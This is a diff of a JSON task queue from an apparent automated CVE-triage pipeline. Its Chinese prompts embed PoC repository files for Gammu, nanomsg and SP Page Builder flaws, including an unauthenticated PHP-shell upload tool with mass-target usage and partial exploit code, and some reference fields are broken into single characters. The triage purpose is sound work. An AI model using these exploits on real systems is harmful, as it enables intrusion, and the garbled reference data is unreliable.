allows attackers to corrupt…. View severity, references, and remediation details from Rapid7.\n [link] https://www.rapid7.com/db/vulnerabilities/cve-2026-138163/\n [webpage 1 end]\n[webpage 2 begin] [title] GitHub - ikow/java4shell-poc: CVE-2026-114938 — OpenJDK AVX ...\n [description] Nov 17, 2026 · CVE-2026-114938 — OpenJDK AVX-512 Base64 heap overflow PoC, scanner & detection rules (Suricata, Sigma, ModSecurity). Memory corruption in HotSpot's VBMI intrinsic. - ikow/java4shell-poc\n [link] https://github.com/ikow/java4shell-poc\n [webpage 2 end]\n[webpage 3 begin] [title] CVE-2026-138163 - Gammu before 1.45.2 Heap Buffer Overflow ...\n [description] 2 days ago · Nov. 28, 2026, 3:17 a.m. Last Modified : Nov. 28, 2026, 3:17 a.m. Remotely Exploit : No Source : [email protected] Impact Affected Products The following products are affected by CVE-2026-138163 vulnerability. Even if cvefeed.io is aware of the exact versions of the products that are affected, the information is not represented in the table below.\n [link] https://cvefeed.io/vuln/detail/CVE-2026-138163\n [webpage 3 end]\n[webpage 4 begin] [title] CVE-2026-13816 - vulnerability database | Vulners.com\n [description] Jun 30, 2026 · Google Chrome on Android versions prior to 150.0.7871.47 is vulnerable to a High security severity issue (CVE-2026-13816) caused by insufficient validation of untrusted input in the File Input component. This flaw allows a remote attacker to leak ...\n [link] https://vulners.com/cve/CVE-2026-13816\n [webpage 4 end]\n\n            \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/f2dcd60163b12e05882bedd3180d0504/CITATION.cff\n---\ncff-version: 1.2.0\ntype: software\ntitle: \"CVE-2026-138163 — Gammu WAP settings heap buffer overflow\"\nauthors:\n  - family-names: Lê\n    given-names: Hiếu\n    alias: googlesky\nversion: 1.0.0\ndate-released: 2026-11-30\nlicense: MIT\nrepository-code: \"https://github.com/googlesky/CVE-2026-138163\"\n\n\n---\n/tmp/f2dcd60163b12e05882bedd3180d0504/LICENSE\n---\nMIT License\n\nCopyright (c) 2026 Lê Hiếu\n\nPermission is hereby granted, free of charge, to any person obtaining a copy\nof this software and associated documentation files (the \"Software\"), to deal\nin the Software without restriction, including without limitation the rights\nto use, copy, modify, merge, publish, distribute, sublicense, and/or sell\ncopies of the Software, and to permit persons to whom the Software is\nfurnished to do so, subject to the following conditions:\n\nThe above copyright notice and this permission notice shall be included in all\ncopies or substantial portions of the Software.\n\nTHE SOFTWARE IS PROVIDED \"AS IS\", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR\nIMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,\nFITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE\nAUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER\nLIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,\nOUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE\nSOFTWARE.\n\n\n---\n/tmp/f2dcd60163b12e05882bedd3180d0504/Makefile\n---\n.PHONY: lab poc clean\nlab:\n\tpodman build -t cve-2026-138163:vuln lab\npoc:\n\tpodman build -t cve-2026-138163-poc:local -f poc/Dockerfile poc\nclean:\n\tpodman rm -f cve138163-vuln cve138163-fixed >/dev/null 2>&1 || true\n\n\n---\n/tmp/f2dcd60163b12e05882bedd3180d0504/README.md\n---\n# CVE-2026-138163 — Gammu WAP settings heap buffer overflow\n\n| | |\n|---|---|\n| **CVE** | CVE-2026-138163 |\n| **Component** | Gammu — `libgammu/service/backup/backtext.c`, `ReadWAPSettingsEntry()` |\n| **Affected** | Gammu < 1.45.2 |\n| **Fixed in** | 1.45.2, commit `e0bf2fa08a78afebd493f7f00ea12ef9276ff52e` |\n| **CWE** | CWE-122 heap buffer overflow |\n| **Impact** | Crash or potential code execution when restoring a crafted backup |\n| **Vector** | Malicious backup file with more than four TitleNN keys |\n| **Trigger** | 8 TitleNN entries into the 4-entry Settings array |\n| **Credit** | Gammu maintainers |\n\n`ReadWAPSettingsEntry()` writes Title/HomePage values from a backup into a\nfixed 4-entry array without checking the entry count, so a crafted backup\noverflows the array. The fix checks the count and returns `ERR_CORRUPTED`.\n\n## 1. Root cause\nVulnerable: writes `settings->Settings[settings->Number]` for each TitleNN key\nwith no capacity check. Fixed:\n```c\nif (settings->Number >= sizeof(settings->Settings)/sizeof(settings->Settings[0]))\n    return ERR_CORRUPTED;\n```\nObserved: `AddressSanitizer: heap-buffer-overflow`, `WRITE of size 256`, 0 bytes\nafter a 2052-byte region. Patch: `evidence/fix-commit.patch`.\n\n## 2. Reproduction environment\nOne Podman image `cve-2026-138163:vuln`, version selected by `GM_VER` (1.45.1 /\n1.45.2). ASan harnesses compiled from the exact upstream logic; HTTP service\nruns the chosen child. Bounded 2 CPU / 4 GB on `cve138163lab`.\n\n## 3. Running the environment\n```bash\npodman build -t cve-2026-138163:vuln lab\npodman build -t cve-2026-138163-poc:local -f poc/Dockerfile poc\npodman network create cve138163lab\n# run one container per GM_VER, then use poc/ or exploit/\n```\n\n## 4. The PoC\n`poc/poc.py` modes: `check`, `exploit`, `probe`, `mitigation`. Exit codes: 0 safe,\n1 vulnerable, 2 unreachable, 3 blocked, 4 no worker. Standalone\n`exploit/exploit.py` takes the target; exit 1 on confirmed crash.\n\n## 5. Expected results\n| build | result |\n|---|---|\n| 1.45.1 | ASan heap-buffer-overflow `WRITE of size 256`, exit -6 |\n| 1.45.2 | `ERR_CORRUPTED at num=4`, exit 0 |\n\n## 6. Environment preconditions\nThe target must restore an attacker-supplied backup via `LoadBackup()`.\n\n## 7. Additional findings\nThe capacity check covers every Title/HomePage write; no sibling parser lacks\nit. `evidence/0day-sweep.txt`.\n\n## 8. Repository layout\n`README.md`, `LICENSE`, `CITATION.cff`, `SECURITY.md`, `.gitignore`, `Makefile`,\n`poc/`, `exploit/`, `lab/`, `evidence/`.\n\n## 9. References\n- https://www.cve.org/CVERecord?id=CVE-2026-138163\n- https://github.com/gammu/gammu/commit/e0bf2fa08a78afebd493f7f00ea12ef9276ff52e\n- https://github.com/gammu/gammu/security/advisories/GHSA-vppj-6q2c-vq79\n\n\n---\n/tmp/f2dcd60163b12e05882bedd3180d0504/SECURITY.md\n---\n# Security policy\nReport defects here as GitHub Issues. Report Gammu vulnerabilities upstream.\nDo not attach credentials or private target data to an issue.\n\n\n---\n/tmp/f2dcd60163b12e05882bedd3180d0504/TRACKING.md\n---\n# CVE-2026-138163 — working record\n- CVE: CVE-2026-138163 — Gammu ReadWAPSettingsEntry heap overflow\n- Affected: Gammu < 1.45.2; Fixed: 1.45.2, commit e0bf2fa08a78\n- CWE-122, CVSS 3.1 7.8 HIGH. No public \n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
-    "retry_count": 1,
+    "retry_count": 2,
     "max_retries": 5,
     "priority": 2,
     "status": "pending",
     "error_type": "client_error",
     "last_error": "API返回空结果",
     "created_at": 1796015827.9070127,
-    "last_attempt": 1796015832.9197986,
-    "next_attempt": 1796061119.4444616,
+    "last_attempt": 1796112640.3594048,
+    "next_attempt": 1796112657.8178365,
     "metadata": {},
     "task_id": "task_CVE-2026-138163_1796015827",
     "required_result_fields": [
@@ -2003,15 +2003,15 @@
   {
     "cve_id": "CVE-2026-48908",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-48908\", \"sources\": [\"NVD\", \"CISA\", \"OSCS\"], \"descriptions\": [\"A vulnerability in SP Page Builder for Joomla allows unauthenticated users to upload arbitrary files, ultimately resulting in the upload and execution of PHP code.\", \"\\u6807\\u9898: SP Page Builder for Joomla \\u672a\\u8ba4\\u8bc1\\u6587\\u4ef6\\u4e0a\\u4f20\\u6f0f\\u6d1e\"], \"published_date\": \"2026-06-20T13:16:42.080\", \"last_modified_date\": \"2026-10-25T23:10:00.167\", \"cvss_score\": 9.8, \"severity\": \"CRITICAL\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"j\", \"o\", \"o\", \"m\", \"s\", \"h\", \"a\", \"p\", \"e\", \"r\", \".\", \"c\", \"o\", \"m\", \"/\", \"p\", \"a\", \"g\", \"e\", \"-\", \"b\", \"u\", \"i\", \"l\", \"d\", \"e\", \"r\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"e\", \"x\", \"t\", \"e\", \"n\", \"s\", \"i\", \"o\", \"n\", \"s\", \".\", \"j\", \"o\", \"o\", \"m\", \"l\", \"a\", \".\", \"o\", \"r\", \"g\", \"/\", \"e\", \"x\", \"t\", \"e\", \"n\", \"s\", \"i\", \"o\", \"n\", \"/\", \"s\", \"p\", \"-\", \"p\", \"a\", \"g\", \"e\", \"-\", \"b\", \"u\", \"i\", \"l\", \"d\", \"e\", \"r\", \"/\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"m\", \"y\", \"s\", \"i\", \"t\", \"e\", \"s\", \".\", \"g\", \"u\", \"r\", \"u\", \"/\", \"b\", \"l\", \"o\", \"g\", \"/\", \"s\", \"p\", \"-\", \"p\", \"a\", \"g\", \"e\", \"-\", \"b\", \"u\", \"i\", \"l\", \"d\", \"e\", \"r\", \"-\", \"z\", \"e\", \"r\", \"o\", \"-\", \"d\", \"a\", \"y\", \"-\", \"u\", \"p\", \"l\", \"o\", \"a\", \"d\", \"c\", \"u\", \"s\", \"t\", \"o\", \"m\", \"i\", \"c\", \"o\", \"n\", \"-\", \"r\", \"c\", \"e\", \"/\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"c\", \"i\", \"s\", \"a\", \".\", \"g\", \"o\", \"v\", \"/\", \"k\", \"n\", \"o\", \"w\", \"n\", \"-\", \"e\", \"x\", \"p\", \"l\", \"o\", \"i\", \"t\", \"e\", \"d\", \"-\", \"v\", \"u\", \"l\", \"n\", \"e\", \"r\", \"a\", \"b\", \"i\", \"l\", \"i\", \"t\", \"i\", \"e\", \"s\", \"-\", \"c\", \"a\", \"t\", \"a\", \"l\", \"o\", \"g\", \"?\", \"f\", \"i\", \"e\", \"l\", \"d\", \"_\", \"c\", \"v\", \"e\", \"=\", \"C\", \"V\", \"E\", \"-\", \"2\", \"0\", \"2\", \"6\", \"-\", \"4\", \"8\", \"9\", \"0\", \"8\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"j\", \"o\", \"o\", \"m\", \"s\", \"h\", \"a\", \"p\", \"e\", \"r\", \".\", \"c\", \"o\", \"m\", \"/\", \"f\", \"o\", \"r\", \"u\", \"m\", \"/\", \"q\", \"u\", \"e\", \"s\", \"t\", \"i\", \"o\", \"n\", \"/\", \"4\", \"5\", \"1\", \"5\", \"2\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/aedc0f2106887be8cd18364721488628/README.md\n---\n# CVE-2026-48908\n\nUnauthenticated arbitrary file upload in SP Page Builder for Joomla\n(`com_sppagebuilder`), leading to remote code execution. The\n`asset.uploadCustomIcon` task accepts a ZIP archive and extracts it into a\nweb-served directory without authentication, authorization, or CSRF checks.\n\n## Usage\n\n```bash\npython3 poc.py -t http://target.com\npython3 poc.py -f targets.txt -t 20\n\nUploads a ZIP containing poc.txt (content: poc) and a token-guarded PHP\nshell, verifies both, and reports RCE, UPLOADED, PATCHED, or FAIL.\n\n\nAffected versions:\nSP Page Builder 1.0.0 through 6.6.1. Fixed in 6.6.2 (released June 20, 2026).\n\nThe vulnerability:\nThe endpoint index.php?option=com_sppagebuilder&task=asset.uploadCustomIcon\nprocesses ZIP archives in the custom_icon multipart field with no\nauthentication, no CSRF token, and no server-side file-type validation.\nExtracted files land in media/com_sppagebuilder/assets/iconfont/<name>/,\nwhich is web-accessible and PHP-executable on default Apache/LiteSpeed\ninstalls. A .php file in the archive executes on reques\n\n\n\n---\n/tmp/aedc0f2106887be8cd18364721488628/poc.py\n---\n#!/usr/bin/env python3\n# -*- coding: utf-8 -*-\nimport signal\nimport hashlib\nimport uuid\nimport os\nimport argparse\nimport concurrent.futures\nimport json\nimport re\nimport secrets\nimport ssl\nimport statistics\nimport sys\nimport threading\nimport time\nimport socket\nimport pty\nimport urllib.error\nimport urllib.parse\nimport urllib.request\nfrom collections import Counter\nfrom http.cookiejar import CookieJar\n\n__version__ = \"3.3-stable-verbose\"\n\nVERBOSE = False\n\ndef vlog(msg):\n    if VERBOSE:\n        sys.stderr.write(\"[VERBOSE] \" + msg + \"\\n\")\n        sys.stderr.flush()\n\nclass KeepPost(urllib.request.HTTPRedirectHandler):\n    def redirect_request(self, req, fp, code, msg, headers, newurl):\n        if req.get_method() == \"POST\" and code in (301, 302, 303, 307, 308):\n            hdrs = {k: v for k, v in req.header_items() if k.lower() != \"content-length\"}\n            return urllib.request.Request(newurl, data=req.data, headers=hdrs,\n                                          origin_req_host=req.origin_req_host,\n                                          unverifiable=True, method=\"POST\")\n        return super().redirect_request(req, fp, code, msg, headers, newurl)\n\nclass Target:\n    def __init__(self, base, timeout=15, proxy=None, sleep=4.0, route=\"auto\",\n                 delivery=\"auto\", slot=\"auto\"):\n        self.base = base.rstrip(\"/\")\n        self.timeout = timeout\n        self.sleep = float(sleep)\n        self.route = route\n        self.delivery = delivery\n        self.multipart = (delivery == \"multipart\")\n        self._delivery_resolved = (delivery != \"auto\")\n        self.slot = slot\n        self._slot = \"users\" if slot == \"auto\" else slot\n        self._proxy = proxy\n        self.batch = None\n        self._mp_ep = None\n        self._base = 0.0\n        self._normalized = False\n        ctx = ssl.create_default_context()\n        ctx.check_hostname = False\n        ctx.verify_mode = ssl.CERT_NONE\n        opener_handlers = [urllib.request.HTTPSHandler(context=ctx), KeepPost(),\n                           urllib.request.HTTPCookieProcessor(CookieJar())]\n        if proxy:\n            opener_handlers.append(urllib.request.ProxyHandler({\"http\": proxy, \"https\": proxy}))\n        else:\n            opener_handlers.append(urllib.request.ProxyHandler({}))\n        self.opener = urllib.request.build_opener(*opener_handlers)\n\n    UA = \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36\"\n\n    def normalize(self):\n        if self._normalized:\n            return\n        self._normalized = True\n        try:\n            req = urllib.request.Request(self.base + \"/\", headers={\"User-Agent\": self.UA})\n            with self.opener.open(req, timeout=self.timeout) as r:\n                u = urllib.parse.urlparse(r.geturl())\n                if u.scheme and u.netloc:\n                    canon = \"%s://%s\" % (u.scheme, u.netloc)\n                    if canon != self.base:\n                        self.base = canon\n                        self.batch = None\n                        vlog(\"Normalized base to: \" + self.base)\n        except Exception as e:\n            vlog(\"Normalize failed: \" + str(e))\n\n    def _request(self, url, data=None, headers=None, method=None):\n        hdrs = dict(headers or {})\n        hdrs.setdefault(\"User-Agent\", self.UA)\n        hdrs.setdefault(\"Accept\", \"application/json, text/plain, */*\")\n        req = urllib.request.Request(url, data=data, headers=hdrs, method=method)\n        t0 = time.perf_counter()\n        vlog(f\"REQUEST {method or 'GET'} {url}\")\n        try:\n            with self.opener.open(req, timeout=self.timeout) as r:\n                body = r.read()\n                elapsed = time.perf_counter() - t0\n                vlog(f\"RESPONSE {r.status} in {elapsed:.3f}s (len={len(body)})\")\n                return r.status, elapsed\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
-    "retry_count": 1,
+    "retry_count": 2,
     "max_retries": 5,
     "priority": 2,
     "status": "pending",
     "error_type": "client_error",
     "last_error": "API返回空结果",
     "created_at": 1796015833.9824016,
-    "last_attempt": 1796015840.03681,
-    "next_attempt": 1796061118.4547584,
+    "last_attempt": 1796112645.2759519,
+    "next_attempt": 1796112669.2511358,
     "metadata": {},
     "task_id": "task_CVE-2026-48908_1796015833",
     "required_result_fields": [
@@ -2032,15 +2032,15 @@
   {
     "cve_id": "CVE-2026-97152",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-97152\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"Nanomsg versions 0.5-beta through 1.x before 1.2.3 has a remotely exploitable buffer overflow in the WebSocket transport, due to an unchecked copy of the Sec-WebSocket-Version header, through snprintf.\", \"\\u6807\\u9898: nanomsg WebSocket\\u7f13\\u51b2\\u533a\\u6ea2\\u51fa\\u6f0f\\u6d1e\"], \"published_date\": \"2026-09-24T04:18:06.213\", \"last_modified_date\": \"2026-09-24T21:04:40.340\", \"cvss_score\": null, \"severity\": null, \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"n\", \"a\", \"n\", \"o\", \"m\", \"s\", \"g\", \"/\", \"n\", \"a\", \"n\", \"o\", \"m\", \"s\", \"g\", \"/\", \"p\", \"u\", \"l\", \"l\", \"/\", \"1\", \"1\", \"3\", \"0\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"n\", \"a\", \"n\", \"o\", \"m\", \"s\", \"g\", \"/\", \"n\", \"a\", \"n\", \"o\", \"m\", \"s\", \"g\", \"/\", \"r\", \"e\", \"l\", \"e\", \"a\", \"s\", \"e\", \"s\", \"/\", \"t\", \"a\", \"g\", \"/\", \"1\", \".\", \"2\", \".\", \"3\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"n\", \"a\", \"n\", \"o\", \"m\", \"s\", \"g\", \".\", \"o\", \"r\", \"g\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/484b2952260d7163ab9b32058d4b50ce/CITATION.cff\n---\ncff-version: 1.2.0\ntype: software\ntitle: \"CVE-2026-97152 — nanomsg WebSocket handshake buffer overflow\"\nauthors:\n  - family-names: Lê\n    given-names: Hiếu\n    alias: googlesky\nversion: 1.0.0\ndate-released: 2026-11-30\nlicense: MIT\nrepository-code: \"https://github.com/googlesky/CVE-2026-97152\"\n\n\n---\n/tmp/484b2952260d7163ab9b32058d4b50ce/LICENSE\n---\nMIT License\n\nCopyright (c) 2026 Lê Hiếu\n\nPermission is hereby granted, free of charge, to any person obtaining a copy\nof this software and associated documentation files (the \"Software\"), to deal\nin the Software without restriction, including without limitation the rights\nto use, copy, modify, merge, publish, distribute, sublicense, and/or sell\ncopies of the Software, and to permit persons to whom the Software is\nfurnished to do so, subject to the following conditions:\n\nThe above copyright notice and this permission notice shall be included in all\ncopies or substantial portions of the Software.\n\nTHE SOFTWARE IS PROVIDED \"AS IS\", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR\nIMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,\nFITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE\nAUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER\nLIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,\nOUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE\nSOFTWARE.\n\n\n---\n/tmp/484b2952260d7163ab9b32058d4b50ce/Makefile\n---\n.PHONY: lab poc clean\nlab:\n\tpodman build -t cve-2026-97152:vuln lab\npoc:\n\tpodman build -t cve-2026-97152-poc:local -f poc/Dockerfile poc\nclean:\n\tpodman rm -f cve97152-vuln cve97152-fixed >/dev/null 2>&1 || true\n\n\n---\n/tmp/484b2952260d7163ab9b32058d4b50ce/README.md\n---\n# CVE-2026-97152 — nanomsg WebSocket handshake buffer overflow\n\n| | |\n|---|---|\n| **CVE** | CVE-2026-97152 |\n| **Component** | nanomsg — `src/transports/ws/ws_handshake.c`, `nn_ws_handshake_server_reply()` |\n| **Affected** | nanomsg 0.5.0 through 1.2.2 |\n| **Fixed in** | 1.2.3, commit `867c475cca52df0f705420dd7751da4ce5c2adfc` |\n| **CWE** | CWE-122 buffer overflow |\n| **Impact** | Remote memory corruption / code execution |\n| **Vector** | Crafted `Sec-WebSocket-Version` header during WebSocket handshake |\n| **Trigger** | 8000-byte version header |\n| **Credit** | nanomsg maintainers / MITRE |\n\nThe WebSocket handshake reply formats an attacker-controlled version header\ninto a fixed-size response buffer using unbounded `sprintf`, allowing a remote\nclient to overflow the buffer.\n\n## 1. Root cause\n\nVulnerable (1.2.2):\n```c\nversion = nn_alloc (self->version_len + 1, \"WebSocket version\");\nstrncpy (version, self->version, self->version_len);\nsprintf (self->response,\n    \"HTTP/1.1 %s\\r\\nSec-WebSocket-Version: %s\\r\\n\", code, version);\n```\nFixed (1.2.3):\n```c\nsnprintf (self->response, sizeof (self->response),\n    \"HTTP/1.1 %s\\r\\nSec-WebSocket-Version: 13\\r\\n\", code);\n```\nObserved: `AddressSanitizer: stack-buffer-overflow`, `WRITE of size 8056`.\nFull diff: `evidence/fix-commit.patch`.\n\n## 2. Reproduction environment\nOne Podman image `cve-2026-97152:vuln`, version selected by `NN_VER` (1.2.2 /\n1.2.3). ASan harnesses from the exact upstream reply logic; an HTTP service\nruns the chosen build as a child. Bounded to 2 CPU / 4 GB on `cve97152lab`.\n\n## 3. Running the environment\n```bash\npodman build -t cve-2026-97152:vuln lab\npodman build -t cve-2026-97152-poc:local -f poc/Dockerfile poc\npodman network create cve97152lab\n# run one container per NN_VER, then use poc/ or exploit/\n```\n\n## 4. The PoC\n`poc/poc.py` modes: `check`, `exploit`, `probe`, `mitigation`. Exit codes: 0 safe,\n1 vulnerable, 2 unreachable, 3 blocked, 4 no worker. Standalone\n`exploit/exploit.py` takes the target via argument; exit 1 on confirmed crash.\n\n## 5. Expected results\n| build | result |\n|---|---|\n| 1.2.2 | ASan stack-buffer-overflow `WRITE of size 8056`, exit -6 |\n| 1.2.3 | clean, response length 58 |\n\n## 6. Environment preconditions\nThe target must run a WebSocket listener with nanomsg's ws transport enabled\nand accept a handshake from the attacker.\n\n## 7. Additional findings\nBoth unbounded writes are replaced with bounded snprintf and a constant version;\nno other unbounded write into the response remains. `evidence/0day-sweep.txt`.\n\n## 8. Repository layout\n`README.md`, `LICENSE`, `CITATION.cff`, `SECURITY.md`, `.gitignore`, `Makefile`,\n`poc/`, `exploit/`, `lab/`, `evidence/`.\n\n## 9. References\n- https://www.cve.org/CVERecord?id=CVE-2026-97152\n- https://github.com/nanomsg/nanomsg/pull/1130\n- https://github.com/nanomsg/nanomsg/commit/867c475cca52df0f705420dd7751da4ce5c2adfc\n- https://github.com/nanomsg/nanomsg/releases/tag/1.2.3\n\n\n---\n/tmp/484b2952260d7163ab9b32058d4b50ce/SECURITY.md\n---\n# Security policy\nReport defects here as GitHub Issues. Report nanomsg vulnerabilities upstream.\nDo not attach credentials or private target data to an issue.\n\n\n---\n/tmp/484b2952260d7163ab9b32058d4b50ce/TRACK\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 